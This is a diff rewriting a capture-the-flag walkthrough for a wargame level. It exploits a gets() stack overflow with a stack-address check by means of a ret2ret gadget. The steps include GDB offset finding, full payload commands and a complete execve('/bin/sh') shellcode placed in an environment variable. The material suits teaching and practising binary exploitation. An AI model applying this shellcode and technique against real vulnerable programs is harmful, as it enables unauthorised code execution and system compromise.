@@ -1,21 +1,71 @@
-# Walkthrough for level2
+========================================
+level2 walkthrough 
+========================================
+Goal: gets overflow, but a check rejects any return address in 0xb... (stack) with exit(1).
+      -> hide shellcode in an environment variable, and reach it indirectly via a ret gadget (ret2ret).
+Bug:  gets() overflow + stack-address check.
+Offset: 80
 
-1. Ran `./level2` with input `a` → program just printed the input back.
-2. Started GDB with `gdb level2`.
-3. Ran `disas main` → saw `main` only calls a function `p`.
-4. Ran `disas p` → found a `gets()` call (buffer overflow possible), followed by a check comparing part of the input against `0xb0000000` (blocks stack addresses, else `exit(1)` is called).
-5. Ran `r` in GDB and sent a unique alphabetic pattern (`AAAABBBBCCCC...`) → got `SIGSEGV` with EIP = `0x55555555`.
-6. Ran `./get_offset.py 55555555` → found the offset is `80`.
-7. Confirmed with `python -c 'print "a"*80+"BBBB"' > payload` and `r < payload` → got `SIGSEGV` with EIP = `0x42424242`, confirming offset `80`.
-8. Since the buffer is on the stack and the check blocks stack addresses, prepared a shellcode (NOP sled + shell-spawning code) to hide in an environment variable instead.
-9. Planned a `ret2ret` approach: overwrite EIP with the address of a `ret` instruction, which pops the stack and jumps to the next address (the environment variable), bypassing the stack-address check.
-10. Set a breakpoint with `b *main+12` and ran `r`.
-11. Ran `x/200xs environ` → found the address of the `exploit` environment variable (`0xbffffb9a`).
-12. Ran `x/200xg 0xbffffb9a` → picked an address inside the NOP sled (`0xbffffeaa`).
-13. Ran `disas main` → found the address of the `ret` instruction at the end of `main` (`0x0804854b`).
-14. Built the final payload with:
-    `python -c 'print "a"*80+"\x4b\x85\x04\x08"+"\xaa\xfe\xff\xbf"' > /tmp/exploit`
-    (80 padding bytes + `ret` address + NOP sled address, both little-endian).
-15. Ran the exploit with:
-    `cat /tmp/exploit - | env -i exploit=$(python -c 'print "\x90"*1000+(shellcode)') ./level2`
-16. Got a shell, checked with `whoami` → confirmed `level3`.
+NOTE: input is read from STDIN. Passing it as an argument (r 'AAAA') does NOT work. Always feed it with < .
+
+
+-- STEP 1: Read main and p --
+[GDB]
+gdb level2
+disas main
+disas p
+Note: p has gets(). Then: if (return_addr & 0xb0000000) == 0xb0000000 -> exit(1).
+      -> cannot put a stack address as the return address. The level1 trick is blocked.
+
+
+-- STEP 2: Find the offset (80) --
+[shell]
+python -c 'print "AAAABBBBCCCCDDDDEEEEFFFFGGGGHHHHIIIIJJJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRRSSSSTTTTUUUUVVVVWWWWXXXXYYYYZZZZaaaabbbbccccddddeeeeffffgggghhhhiiiijjjjkkkkllllmmmmnnnnooooppppqqqqrrrrssssttttuuuuvvvvwwwwxxxxyyyyzzzz"' > /tmp/pat
+[GDB]
+r < /tmp/pat
+Note: SIGSEGV with EIP = 0x55555555 ("UUUU").
+
+[shell]
+./get_offset.py 55555555
+Note: offset = 80.
+
+[shell]
+python -c 'print "a"*80+"BBBB"' > /tmp/pat2
+[GDB]
+r < /tmp/pat2
+Note: EIP = 0x42424242 -> offset 80 confirmed.
+
+
+-- STEP 3: Find the ret gadget and the env-var address --
+[GDB]
+disas main
+Note: the ret instruction at the end of main is 0x0804854b (the ret2ret gadget).
+
+[shell] (start gdb with the shellcode in an env var)
+env -i exploit=$(python -c 'print "\x90"*1000+"\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff/bin/sh"') gdb level2
+[GDB]
+b *main+12
+r
+p getenv("exploit")
+Note: stop once the env is set up, get the address of exploit. Pick an address well inside the
+      NOP sled, e.g. 0xbffffeaa.
+      (If the address shifts, re-check with x/200xs environ. The NOP sled absorbs small drift, so pick a middle address.)
+
+
+-- STEP 4: Final payload --
+[shell]
+python -c 'print "a"*80+"\x4b\x85\x04\x08"+"\xaa\xfe\xff\xbf"' > /tmp/exploit
+cat /tmp/exploit - | env -i exploit=$(python -c 'print "\x90"*1000+"\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff/bin/sh"') ./level2
+whoami
+Note: a*80 (padding) + ret address 0x0804854b (LE) + env-var address 0xbffffeaa (LE).
+      The return address is 0x08.. so it passes the check; the ret then jumps to the next
+      value (env address) -> NOP sled -> shellcode -> /bin/sh. env -i pins the address.
+      whoami -> level3.
+
+Shellcode:
+  \xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff/bin/sh
+  = a standard execve("/bin/sh") shellcode (JMP-CALL-POP to get its own string address, null-free).
+
+One-liner: "I can't put a 0xb.. address in the return slot, so I put the address of a ret in the
+            code (passes the check), and place the env-var (shellcode) address right after it so
+            the ret jumps there indirectly (ret2ret)."
